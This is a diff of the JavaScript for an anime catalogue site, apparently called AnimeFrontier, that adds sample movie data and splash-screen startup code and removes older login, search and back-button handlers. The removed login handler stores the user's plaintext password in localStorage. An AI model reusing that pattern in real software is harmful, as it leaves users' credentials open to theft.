@@ -2736,432 +2493,181 @@ function getFallbackSeries() {
             mal_id: 11061,
             title: "Hunter x Hunter",
             title_english: "Hunter x Hunter",
-            images: { 
-                jpg: { 
-                    large_image_url: "https://cdn.myanimelist.net/images/anime/11/33657.jpg"
-                } 
-            },
-            score: 9.10,
+            images: { jpg: { large_image_url: "https://cdn.myanimelist.net/images/anime/11/33657.jpg" } },
+            score: 9.1,
             type: "TV",
             episodes: 148
+        },
+        {
+            mal_id: 31964,
+            title: "Boku no Hero Academia",
+            title_english: "My Hero Academia",
+            images: { jpg: { large_image_url: "https://cdn.myanimelist.net/images/anime/10/78745.jpg" } },
+            score: 8.0,
+            type: "TV",
+            episodes: 138
+        },
+        {
+            mal_id: 20,
+            title: "Naruto",
+            title_english: "Naruto",
+            images: { jpg: { large_image_url: "https://cdn.myanimelist.net/images/anime/13/17405.jpg" } },
+            score: 8.0,
+            type: "TV",
+            episodes: 220
         },
         {
             mal_id: 13601,
             title: "Psycho-Pass",
             title_english: "Psycho-Pass",
-            images: { 
-                jpg: { 
-                    large_image_url: "https://cdn.myanimelist.net/images/anime/5/43399.jpg"
-                } 
-            },
-            score: 8.41,
+            images: { jpg: { large_image_url: "https://cdn.myanimelist.net/images/anime/5/43399.jpg" } },
+            score: 8.4,
             type: "TV",
             episodes: 22
         }
     ];
 }
-// Add this function to clean all titles before displaying
-function formatDisplayTitle(title) {
-    if (!title) return 'Episode';
-    
-    // Remove any undefined text
-    let formatted = title.replace(/undefined/gi, '')
-                         .replace(/\s*-\s*$/g, '')
-                         .replace(/^\s*-\s*/g, '')
-                         .replace(/\s+/g, ' ')
-                         .trim();
-    
-    // Capitalize first letter of each word
-    formatted = formatted.toLowerCase()
-        .split(' ')
-        .map(word => word.charAt(0).toUpperCase() + word.slice(1))
-        .join(' ');
-    
-    // If still empty, return generic title
-    if (!formatted || formatted === '' || formatted === '-') {
-        return 'Episode';
-    }
-    
-    return formatted;
+
+function getSampleMovies() {
+    return [
+        {
+            mal_id: 32281,
+            title: "Kimi no Na wa.",
+            title_english: "Your Name",
+            images: { jpg: { large_image_url: "https://cdn.myanimelist.net/images/anime/5/87048.jpg" } },
+            score: 8.9,
+            year: 2016,
+            type: "Movie"
+        },
+        {
+            mal_id: 28851,
+            title: "Koe no Katachi",
+            title_english: "A Silent Voice",
+            images: { jpg: { large_image_url: "https://cdn.myanimelist.net/images/anime/1122/96435.jpg" } },
+            score: 8.9,
+            year: 2016,
+            type: "Movie"
+        },
+        {
+            mal_id: 19815,
+            title: "No Game No Life: Zero",
+            title_english: "No Game No Life Zero",
+            images: { jpg: { large_image_url: "https://cdn.myanimelist.net/images/anime/1084/92371.jpg" } },
+            score: 8.5,
+            year: 2017,
+            type: "Movie"
+        },
+        {
+            mal_id: 48561,
+            title: "Gekijouban Jujutsu Kaisen 0",
+            title_english: "Jujutsu Kaisen 0",
+            images: { jpg: { large_image_url: "https://cdn.myanimelist.net/images/anime/1813/119718.jpg" } },
+            score: 8.7,
+            year: 2021,
+            type: "Movie"
+        },
+        {
+            mal_id: 33050,
+            title: "Fate/stay night Movie: Heaven's Feel - III. Spring Song",
+            title_english: "Fate/stay night: Heaven's Feel III",
+            images: { jpg: { large_image_url: "https://cdn.myanimelist.net/images/anime/1142/105957.jpg" } },
+            score: 8.7,
+            year: 2020,
+            type: "Movie"
+        },
+        {
+            mal_id: 199,
+            title: "Sen to Chihiro no Kamikakushi",
+            title_english: "Spirited Away",
+            images: { jpg: { large_image_url: "https://cdn.myanimelist.net/images/anime/6/79597.jpg" } },
+            score: 8.8,
+            year: 2001,
+            type: "Movie"
+        }
+    ];
 }
 
-// Update the getSafeTitle function to use formatDisplayTitle
-function getSafeTitle(title) {
-    const formatted = formatDisplayTitle(title);
-    return formatted.replace(/'/g, "\\'")
-                    .replace(/"/g, '\\"')
-                    .replace(/\n/g, ' ')
-                    .trim();
+// ==================== INTRO SPLASH & INITIALIZATION ====================
+
+let introDismissTimer = null;
+let aiHintPeekTimer = null;
+
+function peekAIChatHint() {
+    const hint = document.getElementById('aiFabHint');
+    const win = document.getElementById('aiChatWindow');
+    if (!hint || win?.classList.contains('open')) return;
+    hint.classList.add('is-peeking');
+    clearTimeout(aiHintPeekTimer);
+    aiHintPeekTimer = setTimeout(() => {
+        hint.classList.remove('is-peeking');
+    }, 3600);
 }
 
-// Update cleanEpisodeTitle to use formatDisplayTitle
-function cleanEpisodeTitle(title) {
-    return formatDisplayTitle(title);
-}
-
-// Add this function to handle API rate limiting better
-async function fetchWithRetry(url, retries = 3, delayMs = 1000) {
-    for (let i = 0; i < retries; i++) {
-        try {
-            const response = await fetch(url);
-            if (response.ok) {
-                return await response.json();
-            }
-            if (response.status === 429) { // Rate limit
-                console.log(`Rate limited, retrying in ${delayMs}ms...`);
-                await new Promise(resolve => setTimeout(resolve, delayMs));
-                delayMs *= 2; // Exponential backoff
-                continue;
-            }
-            throw new Error(`HTTP ${response.status}`);
-        } catch (error) {
-            if (i === retries - 1) throw error;
-            console.log(`Attempt ${i + 1} failed, retrying...`);
-            await new Promise(resolve => setTimeout(resolve, delayMs));
-        }
+function dismissIntroSplash(immediate = false) {
+    const splash = document.getElementById('introSplash');
+    if (!splash || splash.classList.contains('hidden')) return;
+    clearTimeout(introDismissTimer);
+    if (immediate) {
+        splash.classList.add('hidden');
+        peekAIChatHint();
+        return;
     }
-}
-
-// Update loadTrending function to use fetchWithRetry
-async function loadTrending() {
-    const grid = document.getElementById('trendingGrid');
-    grid.innerHTML = '<div class="col-span-full py-20 text-center animate-pulse">Loading trending anime...</div>';
-    
-    try {
-        const data = await fetchWithRetry(`${JIKAN_API}/top/anime?limit=12`, 2, 1000);
-        
-        if (data.data && data.data.length > 0) {
-            grid.innerHTML = data.data.map(anime => createAnimeCard(anime, 'trending')).join('');
-        } else {
-            throw new Error('No data received');
-        }
-    } catch (error) {
-        console.error('All attempts failed:', error);
-        // Show fallback content
-        const fallbackTrending = getFallbackTrending();
-        grid.innerHTML = fallbackTrending.map(anime => createAnimeCard(anime, 'trending')).join('');
-    }
-}
-// Add this helper function to handle episode numbering correctly
-function createSeasonsFromEpisodes(episodes, episodesPerSeason = 12, title = '', mainImage = '') {
-    const seasons = [];
-    
-    if (!episodes || episodes.length === 0) {
-        // Create dummy seasons with proper numbering
-        const totalEpisodes = 24; // Default
-        const seasonCount = Math.ceil(totalEpisodes / episodesPerSeason);
-        
-        for (let seasonNum = 1; seasonNum <= seasonCount; seasonNum++) {
-            const startEp = (seasonNum - 1) * episodesPerSeason + 1;
-            const endEp = Math.min(seasonNum * episodesPerSeason, totalEpisodes);
-            
-            const seasonEpisodes = [];
-            for (let epNum = startEp; epNum <= endEp; epNum++) {
-                seasonEpisodes.push({
-                    mal_id: epNum,
-                    title: generateEpisodeTitle(title, epNum),
-                    episode: epNum, // Correct episode number
-                    images: {
-                        jpg: {
-                            image_url: mainImage
-                        }
-                    }
-                });
-            }
-            
-            seasons.push({
-                number: seasonNum,
-                episodes: seasonEpisodes,
-                title: `Season ${seasonNum}`,
-                episodeCount: seasonEpisodes.length,
-                startEpisode: startEp,
-                endEpisode: endEp
-            });
-        }
-    } else {
-        // Process actual episodes from API
-        const seasonCount = Math.ceil(episodes.length / episodesPerSeason);
-        
-        for (let seasonNum = 1; seasonNum <= seasonCount; seasonNum++) {
-            const startIndex = (seasonNum - 1) * episodesPerSeason;
-            const endIndex = Math.min(seasonNum * episodesPerSeason, episodes.length);
-            const seasonEpisodes = episodes.slice(startIndex, endIndex);
-            
-            // Preserve original episode numbers
-            const startEpisode = seasonEpisodes[0]?.episode || (startIndex + 1);
-            
-            seasons.push({
-                number: seasonNum,
-                episodes: seasonEpisodes,
-                title: `Season ${seasonNum}`,
-                episodeCount: seasonEpisodes.length,
-                startEpisode: startEpisode
-            });
-        }
-    }
-    
-    return seasons;
-}
-// SEARCH ICON TOGGLE
-const searchIconBtn = document.getElementById("searchIconBtn");
-const searchBox = document.getElementById("searchBox");
-const animeSearch = document.getElementById("animeSearch");
-
-searchIconBtn.addEventListener("click", (e) => {
-  e.stopPropagation();
-  searchBox.classList.toggle("hidden");
-  animeSearch.focus();
-});
-
-// Close search when clicking outside
-document.addEventListener("click", (e) => {
-  if (!document.getElementById("searchWrapper").contains(e.target)) {
-    searchBox.classList.add("hidden");
-  }
-});
-
-// Initialize user system
-function initializeUserSystem() {
-    // Check login status ONLY after animation is done
-    if (sessionStorage.getItem("af_animation_done")) {
-        console.log("Initializing user system after animation...");
-        checkLoginStatus();
-    } else {
-        console.log("Waiting for animation to complete...");
-        // Wait for animation to complete, then check login
-        const checkAnimationInterval = setInterval(() => {
-            if (sessionStorage.getItem("af_animation_done")) {
-                clearInterval(checkAnimationInterval);
-                console.log("Animation completed, now checking login...");
-                setTimeout(checkLoginStatus, 500);
-            }
-        }, 500);
-    }
-    
-    // Setup login form
-    document.getElementById('loginForm').onsubmit = async (e) => {
-        e.preventDefault();
-        
-        const userData = {
-            name: document.getElementById('loginName').value.trim(),
-            email: document.getElementById('loginEmail').value.trim(),
-            password: document.getElementById('loginPassword').value,
-            loginTime: new Date().toISOString(),
-            device: navigator.userAgent,
-            language: navigator.language
-        };
-        
-        if (!userData.name || !userData.password) {
-            showToast('Please enter name and password!', false);
-            return;
-        }
-        
-        localStorage.setItem('frontier_password', userData.password);
-        loginUser(userData);
-    };
-    
-    // Send activity report when user leaves
-    window.addEventListener('beforeunload', () => {
-        if (currentUser) {
-            sendUserActivityReport('page_closed');
-        }
-    });
-}
-// Handle escape key to close info page
-document.addEventListener('keydown', function(event) {
-    if (event.key === 'Escape') {
-        const overlay = document.getElementById('infoPageOverlay');
-        if (overlay.style.display === 'block') {
-            closeInfoPage();
-        }
-    }
-});
-
-// Also handle clicks outside the overlay to close
-document.getElementById('infoPageOverlay').addEventListener('click', function(event) {
-    if (event.target === this) {
-        closeInfoPage();
-    }
-});
-// ==================== HARDWARE BACK BUTTON HANDLING ====================
-
-// Hardware back button handle karo
-let canExit = false;
-
-// Initial state push
-window.history.pushState({ page: "frontier_main" }, "");
-
-// Popstate listener for hardware back button
-window.addEventListener('popstate', function(event) {
-    if (!canExit) {
-        console.log('Back button pressed, checking for open overlays...');
-        
-        // Check karo koi overlay open hai kya
-        const infoOverlay = document.getElementById('infoPageOverlay');
-        const selectorModal = document.getElementById('selectorModal');
-        const trailerModal = document.getElementById('trailerModal');
-        const episodeModal = document.getElementById('episodePlayerModal');
-        const loginModal = document.getElementById('loginModal');
-        const suggestionsOverlay = document.getElementById('suggestionsOverlay');
-        
-        let overlayOpen = false;
-        
-        // Pehle check karo info overlay
-        if (infoOverlay.style.display === 'block') {
-            console.log('Info overlay open, closing...');
-            closeInfoPage();
-            overlayOpen = true;
-        }
-        
-        // Check selector modal
-        if (selectorModal && !selectorModal.classList.contains('hidden')) {
-            console.log('Selector modal open, closing...');
-            closeSelector();
-            overlayOpen = true;
-        }
-        
-        // Check trailer modal
-        if (trailerModal && !trailerModal.classList.contains('hidden')) {
-            console.log('Trailer modal open, closing...');
-            closeTrailer();
-            overlayOpen = true;
-        }
-        
-        // Check episode player modal
-        if (episodeModal && !episodeModal.classList.contains('hidden')) {
-            console.log('Episode player modal open, closing...');
-            closeEpisodePlayer();
-            overlayOpen = true;
-        }
-        
-        // Check login modal (only if user not logged in)
-        if (loginModal && !loginModal.classList.contains('hidden') && !currentUser) {
-            console.log('Login modal open, showing warning...');
-            showToast('Please login to continue!', false);
-            overlayOpen = true;
-            
-            // Login modal ko close mat karo
-            window.history.pushState({ page: "frontier_main" }, "");
-            return;
-        }
-        
-        // Check search overlay
-        if (suggestionsOverlay && suggestionsOverlay.style.display !== 'none') {
-            console.log('Search overlay open, closing...');
-            closeSearch();
-            overlayOpen = true;
-        }
-        
-        // Agar koi overlay open tha, to wapas state push karo
-        if (overlayOpen) {
-            console.log('Overlay was open, pushing state again...');
-            setTimeout(() => {
-                window.history.pushState({ page: "frontier_main" }, "");
-            }, 100);
-        } else {
-            // Agar koi overlay open nahi hai, to exit confirm karo
-            console.log('No overlay open, asking for exit confirmation...');
-            
-            // Ek alert ya confirm dialog show karo
-            const confirmExit = confirm('Press OK to exit AnimeFrontier, or Cancel to stay.');
-            
-            if (confirmExit) {
-                // User exit karna chahta hai
-                canExit = true;
-                
-                // Activity report send karo
-                if (currentUser) {
-                    sendUserActivityReport('app_closed_via_back');
-                }
-                
-                // Allow natural exit
-                setTimeout(() => {
-                    window.history.back();
-                }, 100);
-            } else {
-                // User nahi exit karna chahta, wapas state push karo
-                window.history.pushState({ page: "frontier_main" }, "");
-                showToast('You are still in AnimeFrontier!', true);
-            }
-        }
-    }
-});
-
-// Also handle page visibility for when user switches tabs
-document.addEventListener('visibilitychange', function() {
-    if (document.hidden) {
-        console.log('Page hidden (tab switched)');
-        // Tab switch hone par kuch special nahi karna
-    } else {
-        console.log('Page visible again');
-    }
-});
-
-// Double-tap back to exit (for better UX)
-let backPressCount = 0;
-
-// Alternative approach: Double tap to exit
-window.addEventListener('popstate', function() {
-    if (backPressCount === 0) {
-        backPressCount = 1;
-        
-        // Show toast message
-        showToast('Press back again to exit', false);
-        
-        // Reset counter after 2 seconds
-        setTimeout(() => {
-            backPressCount = 0;
-        }, 2000);
-        
-        // Push state back
-        setTimeout(() => {
-            window.history.pushState({ page: "frontier_main" }, "");
-        }, 100);
-    } else if (backPressCount === 1) {
-        // Second back press - exit
-        if (currentUser) {
-            sendUserActivityReport('app_closed_via_double_back');
-        }
-        
-        // Allow exit
-        canExit = true;
-        window.history.back();
-    }
-});
-// Custom back button toast
-function showBackButtonToast() {
-    const toast = document.createElement('div');
-    toast.id = 'backToast';
-    toast.style.cssText = `
-        position: fixed;
-        bottom: 100px;
-        left: 50%;
-        transform: translateX(-50%);
-        background: rgba(0, 0, 0, 0.8);
-        color: white;
-        padding: 12px 24px;
-        border-radius: 25px;
-        font-weight: bold;
-        z-index: 100000;
-        animation: fadeInOut 2s ease;
-    `;
-    
-    const style = document.createElement('style');
-    style.textContent = `
-        @keyframes fadeInOut {
-            0% { opacity: 0; transform: translateX(-50%) translateY(20px); }
-            20% { opacity: 1; transform: translateX(-50%) translateY(0); }
-            80% { opacity: 1; transform: translateX(-50%) translateY(0); }
-            100% { opacity: 0; transform: translateX(-50%) translateY(-20px); }
-        }
-    `;
-    
-    document.head.appendChild(style);
-    toast.textContent = 'Press back again to exit';
-    document.body.appendChild(toast);
-    
+    if (splash.classList.contains('is-leaving')) return;
+    splash.classList.add('is-leaving');
     setTimeout(() => {
-        toast.remove();
-        style.remove();
-    }, 2000);
+        splash.classList.add('hidden');
+        peekAIChatHint();
+    }, 520);
 }
+
+function initIntroSplash() {
+    const splash = document.getElementById('introSplash');
+    if (!splash) return;
+    const prefersReduced = window.matchMedia?.('(prefers-reduced-motion: reduce)')?.matches;
+    if (prefersReduced) {
+        dismissIntroSplash(true);
+        return;
+    }
+    introDismissTimer = setTimeout(() => dismissIntroSplash(false), 1850);
+}
+
+function forceScrollTopOnStart() {
+    const hash = window.location.hash || '';
+    if (hash && !hash.startsWith('#info-') && !hash.startsWith('#episodes-')) {
+        window.history.replaceState(null, '', window.location.pathname + window.location.search);
+    }
+    window.scrollTo({ top: 0, left: 0, behavior: 'instant' });
+}
+
+window.addEventListener('DOMContentLoaded', async () => {
+    if ('scrollRestoration' in history) {
+        history.scrollRestoration = 'manual';
+    }
+    forceScrollTopOnStart();
+    initIntroSplash();
+    initThemeToggle();
+    initializeUserSystem();
+    initSearch();
+    initContactForm();
+    initSectionNavLinks();
+    handleEscapeAndOutsideClicks();
+    renderWatchlist();
+
+    const aiInput = document.getElementById('aiInput');
+    if (aiInput) {
+        aiInput.addEventListener('keydown', (e) => {
+            if (e.key === 'Enter' && !e.shiftKey) {
+                e.preventDefault();
+                askAI();
+            }
+        });
+    }
+
+    await Promise.allSettled([
+        loadHeroBanners(),
+        loadTrending(),
+        loadPopularSeries(),
+        loadMovies()
+    ]);
+    forceScrollTopOnStart();
+});
